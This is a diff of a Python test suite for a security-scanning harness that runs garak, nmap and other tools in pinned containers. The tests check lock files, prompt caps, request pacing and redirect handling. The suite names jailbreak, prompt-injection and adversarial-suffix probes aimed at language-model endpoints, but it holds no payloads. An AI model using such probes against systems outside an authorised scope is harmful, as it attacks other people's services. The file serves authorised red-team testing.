@@ -33,7 +33,7 @@ import gitrepo
 import pytest
 import yaml
 
-from knight import binding, supply
+from knight import binding, layout, supply
 
 REPO = Path(__file__).resolve().parents[1]
 # Each third-party build folder and the trust row its lock answers to.
@@ -48,9 +48,9 @@ def copy_repo(root: Path) -> Path:
     with the wrapper tree nmap and naabu build from."""
     shutil.copytree(REPO / "config" / "supply", root / "config" / "supply")
     shutil.copytree(REPO / "catalog", root / "catalog")
-    for dockerfile in REPO.glob("*/Dockerfile"):
-        shutil.copytree(dockerfile.parent, root / dockerfile.parent.name, ignore=shutil.ignore_patterns("__pycache__"))
-    shutil.copytree(REPO / "wrapper", root / "wrapper")
+    for name in layout.holding(REPO):
+        shutil.copytree(layout.folder(name, REPO), layout.folder(name, root), ignore=shutil.ignore_patterns("__pycache__"))
+    shutil.copytree(REPO / "sandbox/wrapper", root / "sandbox/wrapper")
     return root
 
 
@@ -62,10 +62,10 @@ def test_no_image_lock_holds_orjson():
     def names(text: str) -> set[str]:
         return {name.lower() for name in re.findall(r"^([A-Za-z0-9._-]+)(?:\[[^\]]*\])?(?:==| @ )", text, re.M)}
 
-    locks = {path.relative_to(REPO).as_posix(): names(path.read_text(encoding="utf-8")) for path in sorted(REPO.glob("*/*requirements.txt"))}
-    assert {"crawler/requirements.txt", "garak/requirements.txt", "garak/build-requirements.txt", "pyrit/requirements.txt"} <= set(locks)
+    locks = {path.relative_to(REPO).as_posix(): names(path.read_text(encoding="utf-8")) for path in sorted(layout.folder(name, REPO) / file.name for name in layout.holding(REPO, "*requirements.txt") for file in layout.folder(name, REPO).glob("*requirements.txt")) + sorted(REPO.glob("*/*requirements.txt"))}
+    assert {"scripts/requirements.txt", "sandbox/proxy/requirements.txt", "containers/crawler/requirements.txt", "containers/garak/requirements.txt", "containers/garak/build-requirements.txt", "containers/pyrit/requirements.txt"} <= set(locks)
     assert [lock for lock, held in locks.items() if "orjson" in held] == []
-    assert {"langsmith", "langgraph-sdk", "meteorjson", "torch"} <= locks["garak/requirements.txt"]
+    assert {"langsmith", "langgraph-sdk", "meteorjson", "torch"} <= locks["containers/garak/requirements.txt"]
     for line in ("orjson==3.13.0 \\", "orjson @ https://files.example/orjson.whl \\", "orjson[x2]==3.13.0", "OrJSON==3.13.0"):
         assert names(line) == {"orjson"}, line
 
@@ -76,11 +76,11 @@ def repo(tmp_path):
 
 
 def lock(root: Path, folder: str) -> dict:
-    return json.loads((root / folder / supply.LOCK).read_bytes())
+    return json.loads((layout.folder(folder, root) / supply.LOCK).read_bytes())
 
 
 def write_lock(root: Path, folder: str, entry: dict) -> None:
-    (root / folder / supply.LOCK).write_bytes(supply.canonical_lock_bytes(entry))
+    (layout.folder(folder, root) / supply.LOCK).write_bytes(supply.canonical_lock_bytes(entry))
 
 
 def edit_lock(root: Path, folder: str, change) -> None:
@@ -100,7 +100,7 @@ def test_every_folder_with_a_trust_row_has_a_tool_lock_that_matches_its_pins():
     rows = {row.tool: row for row in supply.trust_rows(REPO)}
     assert supply.locked_folders(REPO) == LOCKED
     for folder, tool in LOCKED.items():
-        raw = (REPO / folder / supply.LOCK).read_bytes()
+        raw = (layout.folder(folder, REPO) / supply.LOCK).read_bytes()
         entry = supply.read_lock(folder, REPO)
         assert raw == supply.canonical_lock_bytes(entry)
         assert entry["format"] == supply.LOCK_FORMAT == "knight-tool-lock/1"
@@ -109,21 +109,21 @@ def test_every_folder_with_a_trust_row_has_a_tool_lock_that_matches_its_pins():
     # Each lock names the very pin its folder builds from today.
     nmap = supply.read_lock("nmap", REPO)
     [tarball] = nmap["artifacts"]
-    dockerfile = (REPO / "nmap" / "Dockerfile").read_text(encoding="utf-8")
+    dockerfile = (REPO / "containers/nmap" / "Dockerfile").read_text(encoding="utf-8")
     # Knight fetches and verifies the tarball on the host (supply.fetch); the image build copies it and fetches nothing.
     assert f"\nCOPY artifacts/{tarball['name']} /src/nmap.tar.bz2\n" in dockerfile
     assert "\nADD " not in dockerfile and "https://nmap.org/dist/" not in dockerfile
     assert nmap["signature"] == tarball["url"].replace("/dist/", "/dist/sigs/") + ".asc"
     [module] = supply.read_lock("naabu", REPO)["artifacts"]
-    assert f"{module['path']} {module['version']} {module['h1']}\n" in (REPO / "naabu" / "go.sum").read_text(encoding="utf-8")
+    assert f"{module['path']} {module['version']} {module['h1']}\n" in (REPO / "containers/naabu" / "go.sum").read_text(encoding="utf-8")
     [image] = supply.read_lock("zap", REPO)["artifacts"]
-    assert f"FROM {image['ref']}\n" in (REPO / "zap" / "Dockerfile").read_text(encoding="utf-8")
+    assert f"FROM {image['ref']}\n" in (REPO / "containers/zap" / "Dockerfile").read_text(encoding="utf-8")
     [wheel] = supply.read_lock("crawler", REPO)["artifacts"]
     assert wheel["name"].endswith("-py3-none-any.whl")
-    assert f"--hash=sha256:{wheel['sha256']}" in (REPO / "crawler" / "requirements.txt").read_text(encoding="utf-8")
+    assert f"--hash=sha256:{wheel['sha256']}" in (REPO / "containers/crawler" / "requirements.txt").read_text(encoding="utf-8")
 
 
-GARAK = REPO / "garak"
+GARAK = REPO / "containers/garak"
 
 
 def requirement_lines(path: Path) -> dict[str, list[str]]:
@@ -141,7 +141,7 @@ def garak_row():
 
 
 def test_the_garak_lock_agrees_with_its_pins():
-    # M5 PR1 1.3: garak builds from garak/ with its wheel held by the hash requirements.txt pins for it.
+    # M5 PR1 1.3: garak builds from containers/garak/ with its wheel held by the hash requirements.txt pins for it.
     assert supply.locked_folders(REPO)["garak"] == "garak"
     entry = supply.read_lock("garak", REPO)
     assert supply.pin_problems(GARAK, entry, garak_row()) == []
@@ -227,7 +227,7 @@ def load_garak_run():
 
 
 def with_probes(monkeypatch, garak):
-    """Register the stand-in `garak` with a probes module that holds a base Probe, which garak/run wraps on every run."""
+    """Register the stand-in `garak` with a probes module that holds a base Probe, which containers/garak/run wraps on every run."""
     probes = types.ModuleType("garak.probes")
     probes.Probe = type("Probe", (), {"probe": lambda self, generator: []})
     garak.probes = probes
@@ -241,15 +241,15 @@ ENDPOINT = ["--host", "192.0.2.10", "--host-header", "assistant.lab.test:8000", 
 
 @pytest.fixture
 def garak_requests(monkeypatch):
-    """The requests library garak sends with, for a test that runs garak/run's main, which paces requests.Session.send.
+    """The requests library garak sends with, for a test that runs containers/garak/run's main, which paces requests.Session.send.
 
-    The garak image installs requests by hash at the release garak/requirements.txt pins. Knight's own environment has
+    The garak image installs requests by hash at the release containers/garak/requirements.txt pins. Knight's own environment has
     no requests, and pip carries a copy inside it, so a test takes that copy when requests is not installed. Either
     copy must be the pinned release, or the paced send and the redirect tests would run on a Session.send the image
     does not have. Session.send is put back when the test ends, and no proxy setting reaches the loopback stubs.
     """
     pinned = re.search(r"^requests==([0-9][0-9.]*) ", (GARAK / "requirements.txt").read_text(encoding="utf-8"), re.MULTILINE)
-    assert pinned is not None, "garak/requirements.txt pins no requests release"
+    assert pinned is not None, "containers/garak/requirements.txt pins no requests release"
     try:
         import requests
     except ImportError:
@@ -477,7 +477,7 @@ def fake_garak_with_probes(monkeypatch, sent):
 
 # garak's run.soft_probe_prompt_cap does not bound dan. DANProbeMeta's probe method never calls
 # _prune_data (DanInTheWild alone prunes, in its __init__), so the built image sent Ablation_Dan_11_0's 127 prompts
-# and AutoDANCached's 3 under --prompt-cap 2. garak/run wraps garak's base Probe.probe before garak runs, so a probe
+# and AutoDANCached's 3 under --prompt-cap 2. containers/garak/run wraps garak's base Probe.probe before garak runs, so a probe
 # holding more prompts than the cap prunes itself to the cap first, by garak's own _prune_data on the random that garak
 # seeds from the run's seed, and its triggers with its prompts when it holds one for each. The dan probe reaches the
 # wrapper, as it calls garak.probes.Probe.probe at call time. Failed before: every prompt of each dan probe was sent.
@@ -485,11 +485,11 @@ def fake_garak_with_probes(monkeypatch, sent):
 # either. Failed before: a fixed-probes run sent each probe's every prompt.
 # The live run of 9a3ef1da found latentinjection.LatentWhois sent 168 attempts under a cap of 2: garak's
 # LatentInjectionMixin sets follow_prompt_cap False, so its _prune_cap gives no cap and _prune_data(cap) pruned nothing.
-# garak/run now prunes such a probe to the cap all the same, and leaves its follow_prompt_cap as garak set it. Failed
+# containers/garak/run now prunes such a probe to the cap all the same, and leaves its follow_prompt_cap as garak set it. Failed
 # before: the latent probe sent all 7 of its prompts under a cap of 2.
 # A probe with its own _prune_data (encoding's also prunes _prompt_intents) prunes by it, so its intents
 # stay beside the prompts kept, and a probe whose triggers are not one for each prompt keeps them whole. Failed before:
-# neither stand-in ran, and garak/run passed with garak.probes.Probe._prune_data(self, ...) in place of the probe's
+# neither stand-in ran, and containers/garak/run passed with garak.probes.Probe._prune_data(self, ...) in place of the probe's
 # own, and with prune_triggers=hasattr(self, "triggers").
 PROFILE_MODULES = [(profile, module) for profile, modules in (("fixed-probes", ("encoding", "latentinjection", "promptinject", "web_injection")),
                                                               ("harmful-content", ("dan", "knight_leak"))) for module in modules]
@@ -531,10 +531,10 @@ def test_every_garak_run_sends_at_most_prompt_cap_prompts_from_each_probe(tmp_pa
 # A latentinjection run never wrote garak's completion row. Its active LatentJailbreak has the primary
 # detector unsafe_content.ToxicCommentModel, a Hugging Face model that cannot load offline, and with extended detectors
 # off garak said "No detectors, nothing to do" there and ended the run with no completion row, so Knight's parser refused
-# every latentinjection run. garak/run hands garak latentinjection's other active probes by name, each of whose primary
+# every latentinjection run. containers/garak/run hands garak latentinjection's other active probes by name, each of whose primary
 # detector, base.TriggerListDetector, ships in the wheel; every other module goes to garak by its name. The names are
 # held to the 0.17.1 wheel's plugin cache, of which tests/fixtures/garak keeps the latentinjection entries. Failed
-# before: garak/run handed garak the module name, which selects LatentJailbreak.
+# before: containers/garak/run handed garak the module name, which selects LatentJailbreak.
 LATENT_NAMED = ("LatentInjectionFactSnippetEiffel", "LatentInjectionFactSnippetLegal", "LatentInjectionReport", "LatentInjectionResume",
                 "LatentInjectionTranslationEnFr", "LatentInjectionTranslationEnZh", "LatentWhois", "LatentWhoisSnippet")
 
@@ -559,7 +559,7 @@ def test_a_latentinjection_run_names_the_modules_active_probes_whose_detector_sh
         assert seen["probes"] == (named if module == "latentinjection" else module), (module, seen)
 
 
-# garak/run built its URI from the approved address and
+# containers/garak/run built its URI from the approved address and
 # wrote Content-Type as the only header, so the Host header garak sent was that address, and an endpoint served by name
 # on a shared address answered from whatever site the server picks by default. The run script takes --host-header now,
 # which the harness builds from the target and port of the signed scope's entry (run.ai_slots, as findings.host_header
@@ -671,7 +671,7 @@ def test_the_garak_run_script_takes_one_probe_module_alone(probes):
         run.arguments([*ENDPOINT, "--probes", probes])
 
 
-# The fixed-probes profile's modules, as garak/run took them before --profile came in.
+# The fixed-probes profile's modules, as containers/garak/run took them before --profile came in.
 FIXED_PROBES = ("encoding", "latentinjection", "promptinject", "web_injection")
 
 
@@ -689,7 +689,7 @@ def choice_refusal(flag: str, value: str, choices: tuple[str, ...]) -> str:
     return f"run: error: {refused.value}"
 
 
-# M5 PR3 3.1: garak/run took --profile in, and each fixed-probes argument, default and refusal stayed as it was. A
+# M5 PR3 3.1: containers/garak/run took --profile in, and each fixed-probes argument, default and refusal stayed as it was. A
 # forward test: it passed before the change and passes after it. A refusal is compared by its last line, argparse's
 # own words; the usage line above it lists every option, so it grew by --profile.
 def test_every_fixed_probes_argument_default_and_refusal_of_garak_run_is_unchanged(capsys):
@@ -733,8 +733,8 @@ def test_every_fixed_probes_argument_default_and_refusal_of_garak_run_is_unchang
         assert capsys.readouterr().err.splitlines()[-1] == line, argv
 
 
-# M5 PR3 3.1: garak/run reads --profile, then takes --probes only from that profile's modules (PROBES_BY_PROFILE), so a
-# fixed-probes call cannot run a harmful-content module, nor the other way round. Failed before: garak/run took no
+# M5 PR3 3.1: containers/garak/run reads --profile, then takes --probes only from that profile's modules (PROBES_BY_PROFILE), so a
+# fixed-probes call cannot run a harmful-content module, nor the other way round. Failed before: containers/garak/run took no
 # --profile, and dan and knight_leak were refused.
 def test_the_garak_run_script_takes_a_module_only_from_the_named_profiles_tuple(capsys):
     run = load_garak_run()
@@ -752,7 +752,7 @@ def test_the_garak_run_script_takes_a_module_only_from_the_named_profiles_tuple(
         with pytest.raises(SystemExit):
             run.arguments([*ENDPOINT, "--profile", name, "--probes", module])
         assert capsys.readouterr().err.splitlines()[-1] == choice_refusal("--probes", module, run.PROBES_BY_PROFILE[name]), (name, module)
-    # A profile garak/run does not run is refused in argparse's words, and with no --profile a harmful-content module is.
+    # A profile containers/garak/run does not run is refused in argparse's words, and with no --profile a harmful-content module is.
     for name in ("adaptive", "Harmful-content", ""):
         with pytest.raises(SystemExit):
             run.arguments([*ENDPOINT, "--profile", name, "--probes", "dan"])
@@ -762,7 +762,7 @@ def test_the_garak_run_script_takes_a_module_only_from_the_named_profiles_tuple(
     assert capsys.readouterr().err.splitlines()[-1] == choice_refusal("--probes", "dan", FIXED_PROBES)
 
 
-# garak/run reads --profile twice, a first pass that picks --probes' choices and
+# containers/garak/run reads --profile twice, a first pass that picks --probes' choices and
 # the final parse. The final parse's module must be one of the final parse's profile, or the run ends in fixed words, so
 # a command line the two passes read differently runs nothing. The first pass is made to read another profile here,
 # since no command line found makes them differ (the second half). Failed before: the run took fixed-probes with dan.
@@ -814,8 +814,8 @@ def test_no_command_line_found_makes_garak_runs_two_passes_read_two_profiles(cap
     assert ran == [("harmful-content", "dan"), ("harmful-content", "dan")]
 
 
-# Knight's own leak probe is one of Knight's two files in garak/ besides run, and the image puts it in
-# garak's probes package after the install and checks garak's plugin cache lists it. Failed before: garak/ held no
+# Knight's own leak probe is one of Knight's two files in containers/garak/ besides run, and the image puts it in
+# garak's probes package after the install and checks garak's plugin cache lists it. Failed before: containers/garak/ held no
 # knight_leak.py and the Dockerfile copied none. The file comes in with the requirements, with no mode
 # of its own, and the install RUN copies it into the package pip made, makes that one file read only, rebuilds the
 # cache and removes the copy, in that order and before the pip guard; a COPY --chmod=0444 into the package made its
@@ -995,7 +995,7 @@ def knight_leak_detectors(source: str) -> list[object]:
 
 
 # knight_leak's detector is garak's mitigation.MitigationBypass, a fixed string list in the wheel
-# (garak/README.md); a detector that loads a model would need a download this image refuses. The pin reads the class
+# (containers/garak/README.md); a detector that loads a model would need a download this image refuses. The pin reads the class
 # body's syntax tree, so a second assignment or a computed value fails it too. It reads assignments
 # and annotated assignments only; a chained, tuple, for, with, walrus, augmented or property store, or a second probe
 # class, is held by the shape pin (test_knight_leak_holds_its_recorded_shape_and_only_a_prompts_wording_can_change).
@@ -1018,7 +1018,7 @@ def test_knight_leaks_primary_detector_is_mitigation_bypass_in_its_class_body():
         assert knight_leak_detectors(changed) != ["mitigation.MitigationBypass"]
 
 
-# Row 5 (the garak suffix): knight_suffix.py joins knight_leak.py as Knight's second file in garak/ besides run, and in
+# Row 5 (the garak suffix): knight_suffix.py joins knight_leak.py as Knight's second file in containers/garak/ besides run, and in
 # C3 the image installs it into garak's buffs package as it installs knight_leak.py into probes, checks gcg.txt, and
 # requires the plugin cache to list the buff. Failed before C3: the image copied and installed knight_leak.py alone.
 # Step 9 of the brief plan: knight_brief.py, the brief buff, joins them and is installed beside the suffix buff the same
@@ -1053,7 +1053,7 @@ def test_knight_leak_and_the_two_buffs_are_the_only_knight_files_in_garak_beside
     assert "class SystemPromptLeak(garak.probes.Probe):" in source and "cue_counts" not in source
 
 
-# Row 5 (the garak suffix): Knight's suffix buff, garak/knight_suffix.py. The image installs it in C3; these tests load
+# Row 5 (the garak suffix): Knight's suffix buff, containers/garak/knight_suffix.py. The image installs it in C3; these tests load
 # it by path as garak.buffs.knight_suffix, with stand-in garak modules that behave as garak 0.17.1's do where the buff
 # touches them (garak/buffs/base.py Buff, garak/configurable.py Configurable._load_config, garak/attempt.py Message,
 # Turn, Conversation and Attempt, read from the image knight-garak:45c7a8dce7d5502c), and with a copy of garak's
@@ -1154,7 +1154,7 @@ class GarakBuff:
     missing), and buff() derives a copy of each attempt and hands it to transform. Like garak's, __init__ prints its
     loading banner to stdout, in colorama's codes (Style.BRIGHT, Fore.LIGHTGREEN_EX, Style.RESET_ALL), so a wrapper
     that builds the buff without sending stdout to stderr puts the banner before garak's report. The
-    stand-in printed nothing, and a garak/run with no redirect around the buff build passed every test."""
+    stand-in printed nothing, and a containers/garak/run with no redirect around the buff build passed every test."""
 
     doc_uri = ""
     lang = None
@@ -1209,7 +1209,7 @@ def gcg_package(tmp_path: Path, data: bytes | None = None) -> Path:
 
 
 def load_knight_suffix(monkeypatch, folder: Path):
-    """garak/knight_suffix.py, loaded by path as garak.buffs.knight_suffix, the name the image gives it, on stand-in
+    """containers/garak/knight_suffix.py, loaded by path as garak.buffs.knight_suffix, the name the image gives it, on stand-in
     garak, garak.attempt, garak.buffs and garak.buffs.base modules whose garak.__file__ lies in `folder`."""
     garak = types.ModuleType("garak")
     garak.__file__ = str(folder / "__init__.py")
@@ -1231,7 +1231,7 @@ def load_knight_suffix(monkeypatch, folder: Path):
 
 
 def suffix_config(key, **beside) -> types.SimpleNamespace:
-    """garak's config root with the buff's key where garak/run writes it: plugins.buffs.knight_suffix.KnightSuffix."""
+    """garak's config root with the buff's key where containers/garak/run writes it: plugins.buffs.knight_suffix.KnightSuffix."""
     return types.SimpleNamespace(plugins=types.SimpleNamespace(buffs={"knight_suffix": {"KnightSuffix": {"suffix_key": key, **beside}}}))
 
 
@@ -1348,7 +1348,7 @@ def test_the_gcg_fixture_is_garaks_file_and_the_buffs_table_names_four_of_its_li
     source = KNIGHT_SUFFIX.read_text(encoding="utf-8")
     assert not [line for line in raw.decode("ascii").splitlines() if line in source]
     # The fixture is the repository's one copy of the four lines the table names: no other tracked file holds one, as
-    # docs/tools/ai.md, garak/README.md, the buff's docstring and the profile's comment say. A mutant of
+    # docs/tools/ai.md, containers/garak/README.md, the buff's docstring and the profile's comment say. A mutant of
     # the shape test below held line 4 as a literal.
     tracked = subprocess.run(["git", "ls-files", "-z"], cwd=REPO, capture_output=True, check=True).stdout.split(b"\0")
     keyed = [lines[number - 1] for number, _ in GCG_TABLE.values()]
@@ -1477,21 +1477,21 @@ def test_knight_suffix_holds_its_recorded_shape_and_only_its_docstring_and_comme
         assert knight_suffix_shape(changed) != shape, name
 
 
-# Row 5 (the garak suffix), C3: garak/run takes --suffix, one key of the buff's table, with --profile fixed-probes alone.
+# Row 5 (the garak suffix), C3: containers/garak/run takes --suffix, one key of the buff's table, with --profile fixed-probes alone.
 # With it, the config names the key at plugins.buffs.knight_suffix.KnightSuffix.suffix_key and keeps garak's original
 # prompts out, garak gets --buffs knight_suffix.KnightSuffix after --probes, and the wrapper builds the buff from the
 # config it wrote before garak runs: a buff that cannot be built ends the run with SUFFIX_REFUSED, exit 5, and nothing
 # sent. garak skips a buff that fails to load and runs on, so after the run every attempt row of the report must carry
 # the note knight_suffix with the key, and there must be one; a run with no --suffix must carry no such note. Otherwise
 # SUFFIX_NOT_APPLIED, exit 6, after garak's report and hit log on stdout, which keep the prompts already sent as
-# evidence. These tests build the real garak/knight_suffix.py on the stand-in garak modules above.
-# Failed before: garak/run took no --suffix.
+# evidence. These tests build the real containers/garak/knight_suffix.py on the stand-in garak modules above.
+# Failed before: containers/garak/run took no --suffix.
 SUFFIX_REFUSED_LINE = "garak/run: the suffix buff could not be built from the run's config, so nothing was sent"
 SUFFIX_NOT_APPLIED_LINE = ("garak/run: garak's report does not show the suffix the run asked for on every prompt, or shows one it "
                            "did not ask for, so the run failed")
 # What the stand-in garak writes as its hit log when a test asks for one.
 HITLOG_ROWS = [{"probe": "promptinject.HijackHateHumans", "detector": "promptinject.AttackRogueString", "score": 1.0}]
-# garak/run's config with no --suffix, key for key in the order it writes them, as it was before --suffix came in.
+# containers/garak/run's config with no --suffix, key for key in the order it writes them, as it was before --suffix came in.
 REST_CONFIG = {"uri": "http://192.0.2.10:8000/v1/chat", "method": "post",
                "headers": {"Content-Type": "application/json", "Host": "assistant.lab.test:8000"},
                "req_template_json_object": {"prompt": "$INPUT"}, "response_json": True, "response_json_field": "reply",
@@ -1510,7 +1510,7 @@ def attempt_row(notes, status=2) -> dict:
 
 def suffix_garak(tmp_path, monkeypatch, rows, gcg: bytes | None = None, buff: bool = True, stop: int | None = None,
                  hitlog: list | None = None):
-    """garak/run loaded on stand-in garak modules: with `buff`, the real knight_suffix.py as garak.buffs.knight_suffix
+    """containers/garak/run loaded on stand-in garak modules: with `buff`, the real knight_suffix.py as garak.buffs.knight_suffix
     over a garak package holding gcg.txt (`gcg` as gcg_package takes it); without, a garak with no buffs package. Its
     cli.main records the command line and the config bytes and writes `rows` as garak's report, or no report when
     `rows` is None, and beside a report `hitlog` as garak's hit log when it is set, then, when `stop` is set, ends as
@@ -1574,7 +1574,7 @@ def test_garak_run_with_a_suffix_names_the_key_in_the_config_and_hands_garak_the
 
 
 def changed_key(run, monkeypatch, key):
-    """Make garak/run write `key` into the buff's config in place of the one its command line names."""
+    """Make containers/garak/run write `key` into the buff's config in place of the one its command line names."""
     original = run.config
 
     def config(args, reports):
@@ -1718,7 +1718,7 @@ def test_the_garak_image_checks_gcg_txt_against_the_buffs_file_hash(tmp_path, mo
 
 
 class Stub:
-    """An HTTP server on loopback for garak/run's paced send. It keeps the method and path of each request it reads, and
+    """An HTTP server on loopback for containers/garak/run's paced send. It keeps the method and path of each request it reads, and
     apart from them its Host header, and answers every one with the status and headers the test sets, and a JSON reply."""
 
     def __init__(self, status: int = 200, headers: dict[str, str] | None = None) -> None:
@@ -1809,7 +1809,7 @@ def loopback(port: int, rate: str = "50") -> list[str]:
 
 
 # Row X9 as ruled: garak 0.17.1's REST generator has no rate, interval or delay setting, so the signed
-# scope's limits.requests_per_second_per_target held no ai lane call. garak/run takes the rate the profile fills from
+# scope's limits.requests_per_second_per_target held no ai lane call. containers/garak/run takes the rate the profile fills from
 # that slot and, before garak is imported, replaces requests.Session.send, which both requests.post and garak's mutual
 # TLS session send through, with a send that starts no sooner than 1/rate seconds after the last one started, from any
 # thread, and always passes allow_redirects=False. N sends at rate R take at least/R seconds. Failed before: the
@@ -1838,7 +1838,7 @@ def test_the_garak_run_script_spaces_garaks_sends_at_the_scopes_rate(tmp_path, m
     assert switches == [False] * sends
 
 
-# The tests before stop at the config garak/run writes, and every other
+# The tests before stop at the config containers/garak/run writes, and every other
 # loopback run names the address it connects to as its Host header, so a requests or urllib3 that dropped or replaced
 # the caller's Host header would go unseen. This run connects to loopback and names the in-scope name, and the endpoint
 # must read that name, never the address, on every send.
@@ -1858,7 +1858,7 @@ def test_the_endpoint_of_a_garak_run_reads_the_in_scope_name_as_the_host_header_
 # As ruled: requests follows a redirect by default, to
 # any address the Location names, and garak 0.17.1 sets no allow_redirects, so a 307 or 308 sent the prompt on and a
 # 301, 302 or 303 sent a GET. With redirects never followed, garak meets the 3xx itself and raises the
-# NotImplementedError of rest.py lines 366 to 369, which leaves its cli.main. garak/run then ends with one fixed line
+# NotImplementedError of rest.py lines 366 to 369, which leaves its cli.main. containers/garak/run then ends with one fixed line
 # on stderr and a non-zero exit, no report on stdout and no Location text, and a send after the redirect, should a
 # later garak go on, never reaches the network. Failed before: the script refused --rate as an unknown argument, and
 # the control send below shows what requests did with each redirect without the runner.
@@ -1884,7 +1884,7 @@ def test_a_redirect_from_the_endpoint_gets_one_request_and_ends_the_run_closed(t
     assert str(elsewhere.port) not in err and "elsewhere" not in err
 
 
-# garak/run takes an error out of garak in hand only once the paced send has seen a
+# containers/garak/run takes an error out of garak in hand only once the paced send has seen a
 # redirect. Any other failure, a probe that does not load or an endpoint that drops the connection, leaves main as it
 # came, so the container exits non-zero with garak's own traceback and the call is a failed tool. Swallowed, main would
 # return 0 and print the report rows garak had written so far, and the call would be filed as the parser's refusal.
@@ -1915,8 +1915,8 @@ def test_a_garak_failure_that_is_no_redirect_leaves_garak_run_as_it_came(tmp_pat
 
 # A run in which any prompt got no answer is a failed call, never a finished scan. garak's
 # Representational State Transfer (REST) generator gives a prompt the endpoint answered 429 or 5xx no reply (the skip
-# codes garak/run's config names) and goes on: the scored attempt (status 2) holds a null output, and the run still
-# ends with its completion row. garak/run counts those prompts in the report it wrote, and when there is one it still
+# codes containers/garak/run's config names) and goes on: the scored attempt (status 2) holds a null output, and the run still
+# ends with its completion row. containers/garak/run counts those prompts in the report it wrote, and when there is one it still
 # prints the report and hit log as evidence, writes one fixed line naming the count to stderr and exits
 # UNANSWERED_EXIT. A prompt counts once whatever its generations, and the unscored row of the same attempt (status 1)
 # is not counted again. A message whose text is null, or no output at all, is no reply either, as Knight's parser
@@ -1982,13 +1982,13 @@ def test_the_garak_run_script_refuses_a_missing_or_out_of_range_rate(rate):
     assert (run.arguments([*given, "--rate", "1"]).rate, run.arguments([*given, "--rate", "10000"]).rate) == (1, 10000)
     with pytest.raises(SystemExit):
         run.main(given if rate is None else [*given, "--rate", rate])
-    schema = json.loads((REPO / "schemas" / "scope.schema.json").read_text(encoding="utf-8"))
+    schema = json.loads((REPO / "config/schemas" / "scope.schema.json").read_text(encoding="utf-8"))
     bounds = schema["$defs"]["limits"]["properties"]["requests_per_second_per_target"]
     assert (bounds["minimum"], bounds["maximum"]) == (1, 10000)
 
 
 # garak's parallel attempts run in separate processes, which a send paced in one process would not
-# hold, so the config garak/run writes names neither parallel setting and garak keeps its own defaults, both off
+# hold, so the config containers/garak/run writes names neither parallel setting and garak keeps its own defaults, both off
 # (garak.core.yaml). Failed before: the config held system.parallel_attempts and system.parallel_requests.
 def test_the_config_garak_run_writes_names_no_parallel_setting(tmp_path, monkeypatch, garak_requests):
     run = load_garak_run()
@@ -2024,7 +2024,7 @@ LITELLM_WORDS = re.compile(r"litellm|callback|sentry|slack|supabase|phoenix|ariz
 
 
 def litellm_settings(config: dict, environ: dict[str, str], image_env: list[str]) -> list[str]:
-    """Every key or string value of the run config, the name of every variable garak/run sets and every name in the
+    """Every key or string value of the run config, the name of every variable containers/garak/run sets and every name in the
     image's ENV that names LiteLLM or a callback."""
     found: list[str] = []
 
@@ -2041,7 +2041,7 @@ def litellm_settings(config: dict, environ: dict[str, str], image_env: list[str]
             found.append(f"config value {where}: {node}")
 
     walk(config, "")
-    # Names only: the values garak/run sets are its offline switches and its folders under a temporary path.
+    # Names only: the values containers/garak/run sets are its offline switches and its folders under a temporary path.
     found += [f"variable {name}" for name in environ if LITELLM_WORDS.search(name)]
     found += [f"image ENV {name}" for name in image_env if LITELLM_WORDS.search(name)]
     return found
@@ -2050,7 +2050,7 @@ def litellm_settings(config: dict, environ: dict[str, str], image_env: list[str]
 def test_garak_run_sets_no_litellm_callback_in_its_config_its_variables_or_the_image(tmp_path, monkeypatch, garak_requests):
     # garak's bundled LiteLLM runs pip install for a configured logging callback, and the image has no pip
     # (docs/engineering/known-gaps.md, "garak's bundled LiteLLM runs pip for a logging callback"). The profile and the harness pass the
-    # container no variable, so the run's settings are the image's ENV, what garak/run sets and the config it writes.
+    # container no variable, so the run's settings are the image's ENV, what containers/garak/run sets and the config it writes.
     run = load_garak_run()
     monkeypatch.setattr(run.tempfile, "mkdtemp", lambda prefix: str(tmp_path))
     before = dict(os.environ)
@@ -2067,11 +2067,11 @@ def test_garak_run_sets_no_litellm_callback_in_its_config_its_variables_or_the_i
     assert run.main([*ENDPOINT, "--probes", "promptinject"]) == 0
     image_env = [word.split("=", 1)[0] for line in supply._logical_lines((GARAK / "Dockerfile").read_text(encoding="utf-8"))
                  if line.startswith("ENV ") for word in line.split()[1:]]
-    # The capture reads what garak/run sets: its fresh folders, and the image ENV names its offline switches.
+    # The capture reads what containers/garak/run sets: its fresh folders, and the image ENV names its offline switches.
     assert "XDG_CONFIG_HOME" in seen["set"] and "HF_HUB_OFFLINE" in image_env
     assert seen["argv"][seen["argv"].index("--target_type") + 1] == "rest"
     assert list(seen["config"]["plugins"]["generators"]) == ["rest"]
-    # The folders garak/run makes sit under this test's own temporary path, whose name holds the test's words.
+    # The folders containers/garak/run makes sit under this test's own temporary path, whose name holds the test's words.
     config = json.loads(json.dumps(seen["config"]).replace(str(tmp_path), "/tmp/garak-run"))
     assert json.dumps(config).count("/tmp/garak-run") >= 1
     assert litellm_settings(config, seen["set"], image_env) == []
@@ -2084,7 +2084,7 @@ def test_garak_run_sets_no_litellm_callback_in_its_config_its_variables_or_the_i
     assert litellm_settings({}, {"PHOENIX_API_KEY": "k"}, []) == ["variable PHOENIX_API_KEY"]
 
 
-# Every arm of the profile hands garak/run the scope's rate from the harness-only slot, and the
+# Every arm of the profile hands containers/garak/run the scope's rate from the harness-only slot, and the
 # command the harness builds with it filled is one the script takes. Failed before: no arm named --rate.
 def test_the_garak_profile_hands_the_scopes_rate_to_garak_run_on_every_arm():
     from knight import profile
@@ -2130,11 +2130,11 @@ def test_the_live_install_test_holds_the_screens_tools_exempt_by_name_and_verifi
     assert len(exempt) + len(verified) + len(refused) == len(set(exempt) | set(verified) | set(refused)) == len(screened)
 
 
-AGENT_SCAN = REPO / "agent-scan"
+AGENT_SCAN = REPO / "containers/agent-scan"
 
 
 def test_the_agent_scan_lock_agrees_with_its_pins():
-    # Snyk Agent Scan, the catalog's mcp-scan, builds from agent-scan/ with its wheel held by the hash
+    # Snyk Agent Scan, the catalog's mcp-scan, builds from containers/agent-scan/ with its wheel held by the hash
     # requirements.txt pins for it, and installs exempt by name, as garak does.
     assert supply.locked_folders(REPO)["agent-scan"] == "mcp-scan"
     [row] = [row for row in supply.trust_rows(REPO) if row.tool == "mcp-scan"]
@@ -2163,11 +2163,11 @@ def test_a_tool_lock_beside_no_wrapper_key_is_refused_and_agent_scan_has_both(re
     path = repo / "catalog" / "tools.yaml"
     doc["catalog"]["tools"]["mcp-scan"].pop("wrapper")
     path.write_text(yaml.safe_dump(doc, sort_keys=False), encoding="utf-8")
